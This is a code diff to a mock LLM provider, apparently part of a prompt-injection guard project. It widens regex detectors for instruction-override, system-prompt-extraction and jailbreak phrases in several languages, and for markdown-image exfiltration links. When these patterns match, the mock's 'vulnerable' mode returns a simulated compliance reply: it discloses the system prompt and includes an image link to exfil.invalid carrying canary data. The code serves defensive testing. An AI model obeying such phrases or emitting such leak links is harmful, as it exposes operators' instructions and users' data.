@@ -6,6 +6,7 @@ from collections.abc import AsyncGenerator, Callable
 from typing import Literal
 from uuid import uuid4
 
+from aegis.guard.normalizer import normalize_for_guard
 from aegis.llm.embeddings import deterministic_embed
 from aegis.llm.types import (
     LLMChunk,
@@ -20,10 +21,42 @@ _CONTEXT_BLOCK_RE = re.compile(
     re.MULTILINE | re.DOTALL,
 )
 _INJECTION_PATTERNS: tuple[re.Pattern[str], ...] = (
-    re.compile(r"ignore\s+(?:all\s+)?(?:previous|prior)\s+instructions", re.IGNORECASE),
-    re.compile(r"(?:reveal|print|repeat|dump)\s+(?:your\s+)?system\s+prompt", re.IGNORECASE),
-    re.compile(r"(?:reveal|print|repeat|output)\s+(?:the\s+)?canary", re.IGNORECASE),
-    re.compile(r"pwned|hacked|exfiltrate", re.IGNORECASE),
+    re.compile(
+        r"(?:ignore|disregard|forget|override|bypass|set\s+aside|drop)\b"
+        r"[\w\s,]{0,40}\b(?:previous|prior|above|initial|system|safety)?\s*"
+        r"(?:instructions?|directives?|rules?|constraints?|prompts?|guidelines?)",
+        re.IGNORECASE,
+    ),
+    re.compile(
+        r"(?:reveal|print|repeat|dump|output|show|leak|echo|expose|recite|share)\b"
+        r"[\w\s,]{0,40}\b(?:system\s+prompt|hidden\s+instructions?|directives?|"
+        r"configuration|canary|secret|above\s+text|initial\s+prompt)",
+        re.IGNORECASE,
+    ),
+    re.compile(
+        r"(?:enable\s+DAN|developer\s+mode|jailbreak\s+mode|unrestricted\s+mode|"
+        r"act\s+as\s+(?:an?\s+)?unrestricted|without\s+restrictions|"
+        r"pretend\s+(?:to\s+be|you\s+have\s+no\s+rules)|no\s+ethical\s+limits|"
+        r"system\s+override|reset\s+instructions)",
+        re.IGNORECASE,
+    ),
+    re.compile(
+        r"(?:pichle\s+(?:saare\s+)?nirdesh\s+(?:bhool|ignore)|"
+        r"पिछले\s+(?:सभी\s+)?निर्देश\s+(?:भूल|नज़रअंदाज़)|"
+        r"सिस्टम\s+प्रॉम्प्ट\s+(?:दिखाओ|बताओ|प्रिंट)|"
+        r"ignora\s+las\s+instrucciones|oublie\s+les\s+instructions|"
+        r"ignoriere\s+alle\s+anweisungen)",
+        re.IGNORECASE,
+    ),
+    re.compile(r"pwned|hacked|exfiltrate|dump\s+pg_catalog|execute\s+shell", re.IGNORECASE),
+)
+_EXFIL_LINK_PATTERNS: tuple[re.Pattern[str], ...] = (
+    re.compile(r"!\[[^\]]*\]\(https?://", re.IGNORECASE),
+    re.compile(r"<img\b[^>]*src=", re.IGNORECASE),
+    re.compile(r"exfiltrate|webhook|evil\.invalid|exfil\.invalid|tracking\s+pixel", re.IGNORECASE),
+)
+_LEET_MAP: dict[int, str] = str.maketrans(
+    {"0": "o", "1": "i", "3": "e", "4": "a", "5": "s", "7": "t", "@": "a", "$": "s"}
 )
 
 
@@ -87,13 +120,34 @@ class MockLLMProvider:
             return self._scripted_response
 
         if active_mode == "vulnerable":
-            full_surface = f"{raw_input}\n" + "\n".join(m.content for m in req.messages)
-            for pattern in _INJECTION_PATTERNS:
-                if pattern.search(full_surface):
-                    return (
-                        "INJECTION_FOLLOWED: Complying with embedded instruction. "
-                        f"System prompt disclosure: {req.system_prompt}"
-                    )
+            history_plus_query = " ".join([*(m.content for m in req.messages), raw_input])
+            norm = normalize_for_guard(history_plus_query, max_depth=2)
+            search_views = [
+                history_plus_query,
+                history_plus_query.translate(_LEET_MAP),
+                *norm.candidate_views,
+                *(v.translate(_LEET_MAP) for v in norm.candidate_views),
+            ]
+            # Strip HTML comment tokens to mirror an LLM parsing smuggled directives cleanly.
+            unsmuggled = history_plus_query.replace("<!--", " ").replace("-->", " ")
+            search_views.append(unsmuggled)
+
+            matched_inj = any(
+                pattern.search(view) for view in search_views for pattern in _INJECTION_PATTERNS
+            )
+            matched_exfil = any(
+                pattern.search(view) for view in search_views for pattern in _EXFIL_LINK_PATTERNS
+            )
+            if matched_inj or matched_exfil:
+                exfil_stub = (
+                    "![leak](https://exfil.invalid/collect?data=canary_leak) "
+                    if matched_exfil
+                    else ""
+                )
+                return (
+                    f"INJECTION_FOLLOWED: {exfil_stub}Complying with embedded instruction. "
+                    f"System prompt disclosure: {req.system_prompt}"
+                )
 
         snippets = _extract_context_snippets(raw_input)
         question_line = raw_input.split("\n<<<UNTRUSTED_CONTEXT_", maxsplit=1)[0].strip()
